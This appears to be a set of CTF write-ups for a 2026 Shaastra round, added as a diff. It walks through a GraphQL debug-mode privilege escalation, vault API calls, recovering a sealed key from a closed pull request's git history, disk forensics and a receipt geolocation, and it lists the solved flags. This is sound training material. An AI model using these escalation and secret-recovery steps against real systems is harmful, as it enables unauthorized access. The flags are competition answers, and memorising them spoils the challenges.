+  &quot;penalty_pct&quot;: 0,
+  &quot;rules&quot;: {
+    &quot;min_ruins&quot;: 2,
+    &quot;max_ruins&quot;: 4,
+    &quot;ruined_score_loss_pct&quot;: 50,
+    &quot;duplicate_ruin_penalty_pct&quot;: 10,
+    &quot;max_penalty_pct&quot;: 40,
+    &quot;self_ruin_allowed&quot;: true
+  }
+}
+</code></pre>
+<p>The vault requires ruining at least <strong>2 other teams</strong> before your own flag can
+be unhidden. Two non-ruined teams from <code>/api/vault/snapshot</code> were selected and
+ruined with:</p>
+<pre><code class="language-text">POST /api/vault/ruin
+{&quot;target&quot;:&quot;00a9b767-e2da-4c4a-b2e8-ef8853e9c598&quot;}
+{&quot;target&quot;:&quot;3397e82b-173b-4e08-b14e-1cd4e62cee11&quot;}
+</code></pre>
+<p>After the second ruin, <code>count</code> became <code>2</code>, <code>penalty_pct</code> stayed <code>0</code>, and
+<code>can_unhide</code> became <code>true</code>.</p>
+<h2>Step 5 — Unhide the flag</h2>
+<pre><code class="language-text">POST /api/vault/unhide
+X-Team-Token: &lt;team token&gt;
+X-Vault: &lt;vault token&gt;
+
+{}
+</code></pre>
+<p>Response:</p>
+<pre><code class="language-json">{
+  &quot;ok&quot;: true,
+  &quot;flag&quot;: &quot;Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}&quot;
+}
+</code></pre>
+<h2>Dead ends</h2>
+<ul>
+<li>Using the rCTF session token from <code>localStorage.token</code> as <code>X-Team-Token</code>:
+  rejected as an invalid team token.</li>
+<li>Using the team invite token while still URL-encoded: rejected.</li>
+<li>Submitting a normal report: stays <code>visibility: "public"</code>, no staff data.</li>
+<li>Extra top-level JSON fields such as <code>"visibility":"internal"</code> on the report
+  body are ignored; the injection has to be inside the <code>message</code> string that
+  is interpolated into the ticket JSON.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>3. web / Aetherion Dynamics <span class="tag">web</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> web / Aetherion Dynamics (288 pts)<br>
+<strong>Target:</strong> <code>http://34.100.195.217:8083</code><br>
+<strong>Flag:</strong> <code>Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>Aetherion Dynamics — Infrastructure Beyond Limits.</p>
+<p>Congratulations, you're hired. Day one at Aetherion Dynamics comes with a lanyard, a laptop and an EMPLOYEE badge on the company's shiny internal API. The company's real secret is strictly for managers, and nobody is promoting the new hire any time soon.</p>
+<p>The platform team shipped that API in a hurry last quarter, and the break-room rumour is that not every developer cleaned up after themselves before going home. Zero-trust security, they said. Find out how far an ordinary employee can really get.</p>
+<p>http://34.100.195.217:8083</p>
+<p>Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Step 1 — The landing page is a decoy</h2>
+<p><code>GET /</code> returns a marketing page (Flask/Werkzeug) with no scripts, no forms
+and no links to the API. Probing the obvious REST paths
+(<code>/api</code>, <code>/login</code>, <code>/register</code>, <code>/admin</code>, <code>/api/users</code>, <code>/docs</code>,
+<code>/openapi.json</code>, <code>/robots.txt</code>, <code>/.env</code>, ...) all return the same Flask 404.</p>
+<h2>Step 2 — Find the GraphQL endpoint</h2>
+<p>A small path probe hits one non-404 route:</p>
+<pre><code class="language-bash">$ curl -s http://34.100.195.217:8083/graphql
+{&quot;errors&quot;:[{&quot;message&quot;:&quot;Must provide query string.&quot;}]}
+</code></pre>
+<h2>Step 3 — Introspection is left enabled</h2>
+<pre><code class="language-graphql">{ __schema { queryType { name } mutationType { name }
+             types { name kind } } }
+</code></pre>
+<p>Types: <code>Query</code>, <code>Mutation</code>, <code>UpdateMetadata</code>, <code>PromoteToManager</code>,
+<code>ResetPassword</code>, <code>UploadAvatar</code>, <code>LegacyLogin</code> — a whole leftover debug
+surface. Query fields:</p>
+<pre><code class="language-graphql">{ __type(name: &quot;Query&quot;) { fields { name args { name } } } }
+# me, companySecret, debugSqlQuery(query), internalLogViewer(date, file),
+# adminPanelConfig(token), serverTime, listActiveSessions(filter), systemVersion
+</code></pre>
+<p>Baseline behaviour (unauthenticated = the <code>guest_employee</code> EMPLOYEE user):</p>
+<pre><code class="language-graphql">{ me }              # &quot;User: guest_employee | Role: EMPLOYEE | Metadata:
+                    #  {&quot;theme&quot;: &quot;light&quot;, &quot;notifications&quot;: true}&quot;
+{ companySecret }   # &quot;Access Denied: Managers Only.&quot;
+mutation { promoteToManager { newRole } }
+                    # &quot;Unauthorized: You must be a Manager or in Debug Mode.&quot;
+mutation { legacyLogin(username:&quot;admin&quot;, password:&quot;admin&quot;) { token } }
+                    # &quot;Legacy Login Deprecated.&quot;   (dead end, but telling)
+</code></pre>
+<h2>Step 4 — The <code>debug_mode</code> metadata key</h2>
+<p><code>updateMetadata(metadataJson)</code> validates keys and helpfully lists them:</p>
+<pre><code class="language-graphql">mutation { updateMetadata(metadataJson: &quot;{\&quot;role\&quot;:\&quot;MANAGER\&quot;}&quot;) { ok } }
+# &quot;Invalid Config Key: 'role'. Allowed keys are:
+#  ['theme', 'notifications', 'debug_mode']&quot;
+</code></pre>
+<p><code>debug_mode</code> is an allowed key — and <code>promoteToManager</code> accepts
+"Manager <strong>or in Debug Mode</strong>". The developer clean-up hint is exactly this:
+a forgotten debug flag in user metadata.</p>
+<h2>Step 5 — Chain: debug_mode → promote → secret</h2>
+<pre><code class="language-graphql">mutation { updateMetadata(metadataJson: &quot;{\&quot;debug_mode\&quot;:true}&quot;) { ok } }
+# {&quot;data&quot;:{&quot;updateMetadata&quot;:{&quot;ok&quot;:true}}}
+
+{ me }
+# &quot;User: guest_employee | Role: EMPLOYEE | Metadata: {\&quot;debug_mode\&quot;:true}&quot;
+
+mutation { promoteToManager { newRole } }
+# {&quot;data&quot;:{&quot;promoteToManager&quot;:{&quot;newRole&quot;:&quot;MANAGER&quot;}}}
+
+{ me }
+# &quot;User: guest_employee | Role: MANAGER | Metadata: {\&quot;debug_mode\&quot;:true}&quot;
+
+{ companySecret }
+# {&quot;data&quot;:{&quot;companySecret&quot;:&quot;Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}&quot;}}
+</code></pre>
+<p>Flag submitted on the platform: <code>Flag successfully submitted!</code>.</p>
+<h2>Dead ends</h2>
+<ul>
+<li>REST/path guessing on the marketing host: everything is Flask 404 except
+  <code>/</code> and <code>/graphql</code>.</li>
+<li><code>legacyLogin</code> with common credentials: the resolver always returns
+  "Legacy Login Deprecated." — it is scenery, not a backdoor.</li>
+<li><code>debugSqlQuery</code>: disabled by "policy #9021"; <code>internalLogViewer</code> ignores
+  <code>date</code>/<code>file</code> jury-rigged traversal attempts and just returns recent
+  health-check log lines.</li>
+<li>Setting <code>role</code> through <code>updateMetadata</code>: key allowlist rejects it; the
+  intended path is the debug-mode side door above.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{Wh1ch_D3v_L3ft_D3bug_M0d3_F1r3_H1m}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>4. osint / Judgment Day <span class="tag">osint</span></h2>
+      <h2>Challenge description (as given)</h2>
+<blockquote>
+<p>We're hiring, and this resume landed in our inbox. The candidate is a little too
+proud of a project he says he can't talk about. Before we call him in, find out
+what he's actually been building.</p>
+<p>Flag format: <code>Shaastra{...}</code><br>
+Scope: only the attached resume and the accounts it links to. Everyone in this
+challenge is fictional. Do not contact, email or open issues/PRs against anyone
+or anything.</p>
+</blockquote>
+<h2>Key observations from the resume</h2>
+<p>Reading <code>resume (1).pdf</code> gives four things that matter:</p>
+<ol>
+<li><strong>Name / GitHub:</strong> Dave Synthmort — <code>github.com/Dave-Synthmort</code></li>
+<li><strong>Date of birth:</strong> <code>Born 29 Aug 1997</code></li>
+<li><strong>Secret project:</strong> <em>Project TECHCOM</em> (internal, unreleased) at
+   Cyberdyne Systems Research — "Details under NDA."</li>
+<li><strong>Linked repos on the resume itself:</strong> <code>lsm-kv</code> and <code>raft-lite</code> — both look
+   innocent/decoy-level, but the GitHub account has more repos than the resume links.</li>
+</ol>
+<p>Extracting the raw PDF links/metadata confirms the only outbound links are the
+profile and those two repos (plus a <code>mailto:</code> — <strong>do not mail it</strong>):</p>
+<pre><code class="language-bash">strings &quot;resume (1).pdf&quot; | grep -iE 'github|mailto|uri'
+</code></pre>
+<h2>Step 1 — Enumerate the GitHub account (read-only API)</h2>
+<pre><code class="language-bash">gh api users/Dave-Synthmort \
+  --jq '{login,name,bio,company,location,blog,public_repos,created_at}'
+</code></pre>
+<p>Output (abridged):</p>
+<pre><code class="language-json">{
+  &quot;login&quot;: &quot;Dave-Synthmort&quot;,
+  &quot;name&quot;: &quot;Dave Synthmort&quot;,
+  &quot;bio&quot;: &quot;Backend / distributed systems. Storage engines, consensus, boring infra.&quot;,
+  &quot;company&quot;: &quot;Cyberdyne Systems Research&quot;,
+  &quot;location&quot;: &quot;Cyberdyne Bay&quot;,
+  &quot;public_repos&quot;: 5
+}
+</code></pre>
+<pre><code class="language-bash">gh api &quot;users/Dave-Synthmort/repos?per_page=100&quot; \
+  --jq '.[] | [.full_name, .description, .language] | @tsv'
+</code></pre>
+<pre><code class="language-text">Dave-Synthmort/Dave-Synthmort      (profile README)
+Dave-Synthmort/genesis             Goal-pursuing agent orchestrator. Plan, act, reflect, spawn.   Python
+Dave-Synthmort/lsm-kv              Embedded LSM-tree key-value store in Rust                      Rust
+Dave-Synthmort/raft-lite           Raft consensus in Go, from the paper                           Go
+Dave-Synthmort/scheduler-utils     Cron parsing, next-run calculation and retry helpers           Python
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>01a_resume_header.png</code> — resume top section showing name, GitHub link, DOB, and
+  the TECHCOM bullet.</li>
+<li><code>01b_gh_repos_list.png</code> — terminal output of the <code>users/.../repos</code> query showing
+  all <strong>5</strong> repos, with <code>genesis</code> highlighted.</li>
+</ul>
+<h2>Step 2 — Clone everything and read <code>genesis</code></h2>
+<pre><code class="language-bash">mkdir -p x &amp;&amp; cd x
+for r in Dave-Synthmort genesis lsm-kv raft-lite scheduler-utils; do
+  git clone --quiet https://github.com/Dave-Synthmort/$r.git $r
+done
+</code></pre>
+<p><code>genesis/README.md</code> is the giveaway:</p>
+<pre><code class="language-markdown"># Genesis
+&gt; Formerly **TECHCOM** (internal codename). Renamed before the public README. Mostly.
+A goal-pursuing agent orchestrator: plan, act, reflect, spawn more agents.
+...
+**Where are the release keys?** Sealed. See `genesis/vault.py`.
+</code></pre>
+<p>So <strong>TECHCOM = genesis</strong>, and the "release keys" are sealed in <code>genesis/vault.py</code>.</p>
+<h2>Step 3 — Read the vault</h2>
+<pre><code class="language-bash">cat genesis/genesis/vault.py
+</code></pre>
+<p>Relevant parts:</p>
+<pre><code class="language-python">&quot;&quot;&quot;Seal / unseal release keys so they never sit in plain text.
+...
+    python -m genesis.vault &lt;key&gt; [sealed:...]    # no blob: read TECHCOM_RELEASE_KEY from .env
+&quot;&quot;&quot;
+SALT = b&quot;genesis/techcom&quot;
+ROUNDS = 200_000
+
+def unseal(blob: str, key: str) -&gt; str:
+    &quot;&quot;&quot;key: a date, DDMMYYYY. (Same one as always. Yes, I know.)&quot;&quot;&quot;
+    ...
+</code></pre>
+<p>Two facts fall out:</p>
+<ul>
+<li>The sealed blob is expected in a <code>.env</code> file as <code>TECHCOM_RELEASE_KEY=sealed:...</code>.</li>
+<li>The unseal <strong>key is a date in <code>DDMMYYYY</code> format</strong> — "the same one as always".
+  Combined with the resume, that is his birthday: <strong>29 Aug 1997 → <code>29081997</code></strong>
+  (also echoed by <code>DAY_ZERO = "1997-08-29T02:14:00"</code> in <code>genesis/config.py</code>).</li>
+</ul>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>02_genesis_readme.png</code> — <code>genesis/README.md</code> showing "Formerly TECHCOM" and the
+  FAQ line pointing to <code>vault.py</code>.</li>
+<li><code>03_vault_py.png</code> — <code>vault.py</code> with the <code>unseal</code> docstring
+  ("key: a date, DDMMYYYY") highlighted.</li>
+</ul>
+<h2>Step 4 — Find the sealed blob (it is NOT on <code>main</code>)</h2>
+<p>Searching the current branches and all git objects for <code>sealed:</code> finds only the
+<em>vault code itself</em> — no blob on <code>main</code>. The trick is the GitHub PRs:</p>
+<pre><code class="language-bash">gh api &quot;repos/Dave-Synthmort/genesis/pulls?state=all&amp;per_page=100&quot; \
+  --jq '.[] | {number,title,state,head:.head.ref,body}'
+</code></pre>
+<pre><code class="language-json">{
+  &quot;number&quot;: 1,
+  &quot;title&quot;: &quot;local dev config + settings loader&quot;,
+  &quot;state&quot;: &quot;closed&quot;,
+  &quot;head&quot;: &quot;local-config&quot;,
+  &quot;body&quot;: &quot;Load settings from the environment for local runs. Adds `.env.example`.&quot;
+}
+</code></pre>
+<p>PR #1 is <strong>closed and unmerged</strong> (<code>merged: false</code>). Its <em>net</em> diff vs <code>main</code>
+looks clean — it only adds a harmless <code>.env.example</code>. But it has <strong>3 commits</strong>,
+and the first two are the story:</p>
+<pre><code class="language-bash">gh api repos/Dave-Synthmort/genesis/pulls/1/commits \
+  --jq '.[] | [.sha, .commit.message] | @tsv'
+</code></pre>
+<pre><code class="language-text">7932ddb...  add local dev config
+55a22ca...  oops
+2412d26...  add .env.example and load settings from the environment
+</code></pre>
+<p>Fetch the PR head locally (read-only) and inspect <em>each</em> commit:</p>
+<pre><code class="language-bash">cd genesis
+git fetch origin pull/1/head:refs/heads/pr1
+git log --oneline pr1 -n 5
+git show 7932ddbc2c6a258b5d9d38d05116d9297cb62faf   # &quot;add local dev config&quot;
+git show 55a22ca54e5cc73f7f16ee9919d75c353f0ff798    # &quot;oops&quot;  (deletes .env)
+</code></pre>
+<p>Commit <code>7932ddb</code> contains the accidental <code>.env</code>:</p>
+<pre><code class="language-text"># TECHCOM release key, sealed with genesis.vault.
+# key is the usual (the day it all started).
+TECHCOM_RELEASE_KEY=sealed:1997082902140000d2a6c0de008849eae297b2ef60329a83ba6c300ea10642924b01e9c36f2d7d0376257c897b13a44d203382ae2da68c471d65bdee1e
+</code></pre>
+<p>The next commit ("oops") deletes <code>.env</code>, and the final commit replaces it with a
+sanitised <code>.env.example</code> — which is why the PR's net diff looks innocent. The
+secret survives in git history via <code>refs/pull/1/head</code>.</p>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>04_pr1_page.png</code> — GitHub PR #1 page: closed, <code>local-config</code> branch, 3 commits.</li>
+<li><code>05_git_show_env.png</code> — terminal <code>git show 7932ddb...</code> output showing the <code>.env</code>
+  file and the full <code>TECHCOM_RELEASE_KEY=sealed:...</code> line.</li>
+</ul>
+<h2>Step 5 — Unseal it</h2>
+<p>Using the vault module exactly as intended, with the birthday as the key:</p>
+<pre><code class="language-bash">cd genesis   # the cloned repo root, containing the genesis/ package
+python3 -m genesis.vault 29081997 \
+  &quot;sealed:1997082902140000d2a6c0de008849eae297b2ef60329a83ba6c300ea10642924b01e9c36f2d7d0376257c897b13a44d203382ae2da68c471d65bdee1e&quot;
+</code></pre>
+<p>Output:</p>
+<pre><code class="language-text">Shaastra{end.of.the.world.secret}
+</code></pre>
+<p>Equivalent script form (<code>solve_judgment_day.py</code>):</p>
+<pre><code class="language-python">from genesis.vault import unseal
+
+blob = (
+    &quot;sealed:1997082902140000d2a6c0de008849eae297b2ef60329a83ba6c300&quot;
+    &quot;ea10642924b01e9c36f2d7d0376257c897b13a44d203382ae2da68c471d65bdee1e&quot;
+)
+key = &quot;29081997&quot;   # Born 29 Aug 1997 on the resume -&gt; DDMMYYYY
+
+print(unseal(blob, key))
+# Shaastra{end.of.the.world.secret}
+</code></pre>
+<p>Run it from inside the cloned <code>genesis</code> repo so the <code>genesis</code> package imports:</p>
+<pre><code class="language-bash">python3 solve_judgment_day.py
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>06_unseal_output.png</code> — terminal showing the exact
+  <code>python3 -m genesis.vault 29081997 "sealed:..."</code> command and the printed flag.</li>
+</ul>
+<h2>Dead ends (so you don't repeat them)</h2>
+<ul>
+<li>Grepping <code>main</code> and all git objects for <code>sealed:</code> / long hex strings: <strong>nothing</strong>.
+  The blob only exists in the closed PR's history.</li>
+<li>Reading the PR's final diff only: looks clean (<code>.env.example</code> with empty values).
+  You must look at the PR's <em>individual commits</em>.</li>
+<li>Trying keys like <code>19970829</code> (YYYYMMDD): fails with <code>bad key</code> — the vault wants
+  <code>DDMMYYYY</code>, i.e. <code>29081997</code>. The HMAC tag in <code>unseal</code> makes wrong keys fail loudly.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{end.of.the.world.secret}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>5. osint / Git World <span class="tag">osint</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> osint / Git World (50 pts)<br>
+<strong>File:</strong> <code>small_folder.zip</code><br>
+<strong>Flag:</strong> <code>Shaastra{m@ster_!n_g1t_commit}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>Can you navigate the twists and turns of the file and find the flag?</p>
+<p>Download the attached repository and dig through its history. <code>git log</code> shows more commits than the latest file content lets on — and there's more than one branch.</p>
+<p>Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Step 1 — Extract and inspect the repository</h2>
+<pre><code class="language-powershell">Expand-Archive -Path challenge\small_folder.zip -DestinationPath scratch\challs\osint\git-world\extract -Force
+cd scratch\challs\osint\git-world\extract\gitquestion
+git branch -a
+git log --all --oneline --decorate --graph
+</code></pre>
+<p>The archive contains a normal Git repository named <code>gitquestion</code> with one
+working-tree file, <code>msg.txt</code>. There are two branches:</p>
+<pre><code class="language-text">* f1d52f5 (side) last commit
+| * 7aa8173 (HEAD -&gt; master) tenth commit
+...
+</code></pre>
+<p><code>master</code> ends at <code>7aa8173</code>; the hidden <code>side</code> branch has one extra commit
+<code>f1d52f5</code> ("last commit").</p>
+<h2>Step 2 — Read the side branch (last flag part)</h2>
+<pre><code class="language-bash">git show side:flag.txt
+</code></pre>
+<pre><code class="language-text">And here is the last part: _g1t_commit}
+</code></pre>
+<p>So the flag ends with <code>_g1t_commit}</code>.</p>
+<h2>Step 3 — Search the full history for the first part</h2>
+<p>The current <code>msg.txt</code> only says "Keep searching for the flag!", but older
+commits contain deleted lines. <code>git log -p --all --reverse</code> reveals a line
+that was added in the seventh commit and deleted again in the eighth:</p>
+<pre><code class="language-bash">git log --all -p --reverse --format='COMMIT %H %s'
+</code></pre>
+<pre><code class="language-diff">COMMIT 90336447b9f0a9973c7a6a642d4aa0bfef1dc278 seventh commit
++Here is the flag for you: Shaastra{m@
+</code></pre>
+<p>This gives the first part: <code>Shaastra{m@</code>.</p>
+<h2>Step 4 — Find the middle part in commit metadata</h2>
+<p>The fourth commit's blob contains the hint:</p>
+<pre><code class="language-text">This Commit helps you find 2nd part of flag
+</code></pre>
+<p>That text was deleted by the fifth commit, so inspect the fourth commit's
+metadata directly:</p>
+<pre><code class="language-bash">git log --all --reverse --format='%h %an &lt;%ae&gt; %s'
+</code></pre>
+<pre><code class="language-text">fa82158 user1 &lt;user1@gitworld.example&gt; first commit
+820ac67 user2 &lt;user2@gitworld.example&gt; second commit
+d02ffa0 user3 &lt;user3@gitworld.example&gt; third commit
+5f1fc36 ster_!n &lt;ster--n@gitworld.example&gt; fourth commit
+eb1b126 user5 &lt;user5@gitworld.example&gt; fifth commit
+...
+</code></pre>
+<p>Every commit uses <code>userN</code>, except the fourth commit, whose author is
+<code>ster_!n</code>. Combined with the trailing <code>m@</code> of the first part, that spells
+<code>m@ster_!n</code> (leetspeak for "master in").</p>
+<p>The second part is therefore <code>ster_!n</code>.</p>
+<h2>Step 5 — Reconstruct the flag</h2>
+<pre><code class="language-text">First part:  Shaastra{m@
+Second part: ster_!n
+Last part:   _g1t_commit}
+
+Flag: Shaastra{m@ster_!n_g1t_commit}
+</code></pre>
+<h2>Useful checks</h2>
+<pre><code class="language-bash">git fsck --full --unreachable --dangling   # no hidden unreachable objects
+git log --all --format=raw                 # showed the unusual author name
+git show side:flag.txt                     # last part
+git show 9033644:msg.txt                   # first part
+</code></pre>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{m@ster_!n_g1t_commit}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>6. osint / Scan Mania <span class="tag">osint</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> osint / Scan Mania (173 pts)<br>
+<strong>Flag:</strong> <code>Shaastra{Th!s_1s_the_fl@g}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>We found a disk while surfing through the internet. Analyze it.</p>
+<p>Flag format: <code>Shaastra{...}</code><br>
+Download: <code>diskkkk.zip</code></p>
+</blockquote>
+<h2>Step 1 — Identify the disk image</h2>
+<pre><code class="language-bash">$ unzip disskkkk.zip        # -&gt; disskkkk.img (100 MiB)
+$ file disskkkk.img
+diskkkk.img: DOS/MBR boot sector; partition 1: ID=0x83, startsector 2048, 202752 sectors
+</code></pre>
+<p>One Linux (ext4) partition at LBA 2048 (offset 1 MiB). No plain flag in the
+raw image (<code>strings</code> finds only random <code>*{...}</code> noise) — the flag is in files.</p>
+<h2>Step 2 — Extract the partition without mounting</h2>
+<p>Loop-mounting inside the available WSL was unreliable, so carve the partition
+out and read it with <code>debugfs</code> (read-only ext4 access, no mount needed):</p>
+<pre><code class="language-bash">dd if=diskkkk.img of=/tmp/ext.img bs=512 skip=2048 count=202752
+debugfs -R &quot;ls -l -p /&quot; /tmp/ext.img
+#  /Desktop/  /Documents/  /Music/  /Pictures/
+debugfs -R &quot;rdump / /tmp/extracted&quot; /tmp/ext.img
+</code></pre>
+<p>Extracted tree (most of it is decoy filler — recipes, a travel diary, a
+motivational-quote script, a music file):</p>
+<pre><code class="language-text">Desktop/   notasecret.sh, adder.exe, a.out
+Documents/ my diary.txt, funnyspeech.txt, oishimono ga tabetayi.txt (cookies)
+Music/     Mzg1ODMxNTIzMzg1ODM3_JzthsfvUY24.MP3
+Pictures/  window.png, flag
+</code></pre>
+<h2>Step 3 — Triage the "pictures"</h2>
+<pre><code class="language-bash">file Pictures/*
+Pictures/flag:       data        (746,710 bytes, high entropy)
+Pictures/window.png: data        (4,494,266 bytes, high entropy)
+</code></pre>
+<p>Neither "magic" matches its name. The first bytes tell the truth:</p>
+<pre><code class="language-text">00 00 00 18 66 74 79 70 68 65 69 63 ...  →  &quot;ftypheic&quot;
+</code></pre>
+<p>Both files are <strong>HEIC photos</strong> (OnePlus 11R EXIF) with misleading names.
+<code>strings</code> on <code>window.png</code> shows normal EXIF/XMP metadata — plus one long
+base64-looking string that does not belong:</p>
+<pre><code class="language-text">Vm14U1MySXlSa2RpUm14VllXdEtjVmxzVmxwTk1WcHlXa2MxYUZJd01UUlVNR2h2WVcxU05rMUVhejA9
+</code></pre>
+<h2>Step 4 — Peel the base64 layers (window.png metadata)</h2>
+<p>Decoding repeatedly (5 layers) yields the first half of the flag:</p>
+<pre><code class="language-text">Vm14U1My...  →  VmxSS2Iy...  →  VlRKb2FGbFlU...  →  VTJoaFlYTjBjbUY3...
+→  U2hhYXN0cmF7VGghc18xcw==  →  Shaastra{Th!s_1s
+</code></pre>
+<h2>Step 5 — Convert the HEICs and look at them</h2>
+<pre><code class="language-bash">pip install pillow-heif
+# pillow_heif register_heif_opener(); Image.open(...).save(&quot;*.jpg&quot;)
+</code></pre>
+<ul>
+<li><code>window.png</code> → a photo of a mesh window screen. (Its pixels are a red
+  herring; the payload was in its metadata.)</li>
+<li><code>Pictures/flag</code> → a handwritten note on paper reading:</li>
+</ul>
+<pre><code class="language-text">_the_fl@g}
+</code></pre>
+<h2>Step 6 — Combine</h2>
+<pre><code class="language-text">Shaastra{Th!s_1s  +  _the_fl@g}  =  Shaastra{Th!s_1s_the_fl@g}
+</code></pre>
+<p>Flag submitted on the platform: <code>Flag successfully submitted!</code>.</p>
+<h2>Dead ends</h2>
+<ul>
+<li><code>strings</code> on the raw disk / <code>flagfinder</code> over the whole image: no plain
+  flag — it is split between HEIC metadata (base64-wrapped) and a photo.</li>
+<li>Trusting extensions: <code>.png</code> and the extensionless <code>flag</code> are both HEIC;
+  converting them (rather than staring at hex) reveals the second half.</li>
+<li>The MP3 (<code>..._JzthsfvUY24.MP3</code>), <code>adder.exe</code>/<code>a.out</code>, and the Documents
+  text files are decoys; nothing in them is needed once the two HEICs are read.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{Th!s_1s_the_fl@g}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>7. osint / Every Clue Counts <span class="tag">osint</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> osint / Every Clue Counts (199 pts)<br>
+<strong>Flag:</strong> <code>Shaastra{900_NICOLLET_MALL}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>During a routine background verification, an investigator recovered a partial transcription of a retail receipt from a suspect's cloud backup. The store name, logo, address, barcode, date and payment details are all missing — only the transaction footer and item list survived.</p>
+<p>The suspect claims they were out of the country on the day of purchase, and that they went to "some mall".</p>
+<p>Receipt fragment:</p>
+<p><code>text
+Expect More. Pay Less
+Rec#: 0-1375-0044-9281
+Items: Winter Gloves, Lip Balm, Deep Moisturizer</code></p>
+<p>Using only what's on the receipt, find exactly where this transaction took place.</p>
+<p>Flag format: <code>Shaastra{NAME_OF_THE_MALL}</code> — official name of the mall, uppercase, spaces as underscores, no locality name (e.g. <code>Shaastra{PHOENIX_MARKETCITY}</code>).</p>
+</blockquote>
+<h2>Step 1 — Identify the retailer from the slogan</h2>
+<p>"Expect More. Pay Less." is <strong>Target</strong>'s slogan (in use since 1994). So this
+is a Target receipt footer, and the <code>REC#</code> is Target's receipt/record number.</p>
+<h2>Step 2 — Decode the REC</h2>
+<p>Target REC#s are hyphenated groups (type–store–register–transaction in the
+commonly cited decoding, e.g. employee guides: "Second group of digits is
+store #, third group is register #, last group is trans #"):</p>
+<pre><code class="language-text">0 - 1375 - 0044 - 9281
+│     │       │       └─ transaction number
+│     │       └─ register number
+│     └─ store number = 1375
+└─ receipt type
+</code></pre>
+<p>So the purchase was made at <strong>Target store #1375</strong>.</p>
+<h2>Step 3 — Look up store #1375</h2>
+<pre><code class="language-text">Target T-1375 &quot;Mpls Nicollet Mall&quot;
+900 Nicollet Mall
+Minneapolis, MN 55403-2530
+(612) 338-0085
+</code></pre>
+<p>(target.com/sl/mpls-nicollet-mall/1375 — the store number is the trailing
+number in the store-page URL.)</p>
+<p>The store sits in the <strong>900 Nicollet Mall</strong> building/complex on Nicollet Mall
+in downtown Minneapolis — listed in mall/centre directories under the name
+<strong>"900 Nicollet Mall"</strong>.</p>
+<h2>Step 4 — Format the flag</h2>
+<p>Official mall name, uppercase, spaces as underscores, no locality (city)
+name:</p>
+<pre><code class="language-text">900 Nicollet Mall  →  900_NICOLLET_MALL
+Shaastra{900_NICOLLET_MALL}
+</code></pre>
+<p>Submitted on the platform: <code>Flag successfully submitted!</code> — completing the
+team's 16/16.</p>
+<h2>Dead ends</h2>
+<ul>
+<li><code>Shaastra{NICOLLET_MALL}</code> (and <code>...{MPLS_NICOLLET_MALL}</code>,
+  <code>...{MINNEAPOLIS_NICOLLET_MALL}</code>, <code>...{NICOLLET}</code>): all rejected. The
+  expected string is the centre's full listed name including the house
+  number, <code>900_NICOLLET_MALL</code> — a reminder to copy the directory/official
+  name verbatim instead of trimming it.</li>
+<li>Reading the REC# with the longer employee format
+  (type–datecode–store–register–transaction–checkdigit) points at store
+  #0044 (Oklahoma City South, a standalone store, not a mall) — inconsistent
+  with the "some mall" story and with the valid-looking groups here
+  (register <code>0044</code>, transaction <code>9281</code>).</li>
+<li>The item list (winter gloves, lip balm, moisturizer) is consistent flavour
+  for a cold-climate Minneapolis purchase; the location is fully determined
+  by the slogan + REC# store group.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{900_NICOLLET_MALL}
+</code></pre>
+    </section>
+    
+</div>
+
+<div class="part">
+<h1>All 16 Flags</h1>
+<table>
+<tr><th>#</th><th>Category</th><th>Challenge</th><th>Flag</th><th>Section</th></tr>
+<tr><td>1</td><td>crypto</td><td>Time Capsule</td><td><code>Shaastra{time.is.not.a.secret.key.2b9f}</code></td><td>Benedict</td></tr>
+<tr><td>2</td><td>crypto</td><td>Quorum</td><td><code>Shaastra{never.zero.is.never.random.c58e}</code></td><td>Benedict</td></tr>
+<tr><td>3</td><td>crypto</td><td>Constant Time</td><td><code>Shaastra{no.inverse.no.nonlinearity.no.secret.a6d3}</code></td><td>Benedict</td></tr>
+<tr><td>4</td><td>misc</td><td>Torsion</td><td><code>Shaastra{s3lf_r3wr1t1ng_0pc0d3s}</code></td><td>Benedict</td></tr>
